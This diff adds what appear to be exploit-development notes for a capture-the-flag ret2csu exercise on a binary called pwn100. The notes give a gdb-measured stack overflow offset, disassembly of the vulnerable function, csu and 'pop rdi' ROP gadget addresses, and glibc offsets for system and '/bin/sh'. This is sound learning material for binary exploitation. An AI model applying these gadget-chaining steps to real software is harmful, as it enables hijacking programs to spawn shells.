@@ -1,0 +1,83 @@
+[gdb: offset from vulnerable buffer to saved return address]
+breakpoint at 0x4006ac (just before calling read_loop)
+Breakpoint 1 at 0x4006ac
+Breakpoint 1, 0x00000000004006ac in ?? ()
+rbp            = 0x7fffffffe110
+buf = rbp-0x40 = 0x7fffffffe0d0
+ret slot=rbp+8 = 0x7fffffffe118
+offset         = 0x48 = 72
+
+[read_loop: count=0xc8 (200) single-byte reads -> payload MUST be 200 bytes]
+
+/mnt/e/projects/BinarySecurityLab/experiments/07_advanced/01_medium_ret2csu/pwn100:     file format elf64-x86-64
+
+
+Disassembly of section .text:
+
+000000000040068e <.text+0x13e>:
+  40068e:	55                   	push   rbp
+  40068f:	48 89 e5             	mov    rbp,rsp
+  400692:	48 83 ec 40          	sub    rsp,0x40
+  400696:	48 8d 45 c0          	lea    rax,[rbp-0x40]
+  40069a:	ba 0a 00 00 00       	mov    edx,0xa
+  40069f:	be c8 00 00 00       	mov    esi,0xc8
+  4006a4:	48 89 c7             	mov    rdi,rax
+  4006a7:	e8 91 ff ff ff       	call   40063d <__gmon_start__@plt+0xfd>
+  4006ac:	bf 84 07 40 00       	mov    edi,0x400784
+  4006b1:	e8 4a fe ff ff       	call   400500 <puts@plt>
+  4006b6:	c9                   	leave
+  4006b7:	c3                   	ret
+
+[csu pop gadget @0x40075a]
+
+/mnt/e/projects/BinarySecurityLab/experiments/07_advanced/01_medium_ret2csu/pwn100:     file format elf64-x86-64
+
+
+Disassembly of section .text:
+
+000000000040075a <.text+0x20a>:
+  40075a:	5b                   	pop    rbx
+  40075b:	5d                   	pop    rbp
+  40075c:	41 5c                	pop    r12
+  40075e:	41 5d                	pop    r13
+  400760:	41 5e                	pop    r14
+  400762:	41 5f                	pop    r15
+  400764:	c3                   	ret
+
+[csu call gadget @0x400740]
+
+/mnt/e/projects/BinarySecurityLab/experiments/07_advanced/01_medium_ret2csu/pwn100:     file format elf64-x86-64
+
+
+Disassembly of section .text:
+
+0000000000400740 <.text+0x1f0>:
+  400740:	4c 89 ea             	mov    rdx,r13
+  400743:	4c 89 f6             	mov    rsi,r14
+  400746:	44 89 ff             	mov    edi,r15d
+  400749:	41 ff 14 dc          	call   QWORD PTR [r12+rbx*8]
+  40074d:	48 83 c3 01          	add    rbx,0x1
+  400751:	48 39 eb             	cmp    rbx,rbp
+  400754:	75 ea                	jne    400740 <__gmon_start__@plt+0x200>
+
+[overlapping pop rdi @0x400763: bytes 5f c3]
+
+/mnt/e/projects/BinarySecurityLab/experiments/07_advanced/01_medium_ret2csu/pwn100:     file format elf64-x86-64
+
+
+Disassembly of section .text:
+
+0000000000400760 <.text+0x210>:
+  400760:	41 5e                	pop    r14
+  400762:	41 5f                	pop    r15
+  400764:	c3                   	ret
+  400765:	66                   	data16
+note: 0x400763 = 0x5f (pop rdi) + 0x400764 = 0xc3 (ret)
+
+[ROPgadget confirmation]
+0x0000000000400763 : pop rdi ; ret
+
+[libc offsets (glibc 2.39)]
+   235: 0000000000087cc0   550 FUNC    WEAK   DEFAULT   17 puts@@GLIBC_2.2.5
+  1050: 0000000000058750    45 FUNC    WEAK   DEFAULT   17 system@@GLIBC_2.2.5
+ 1cc42f /bin/sh
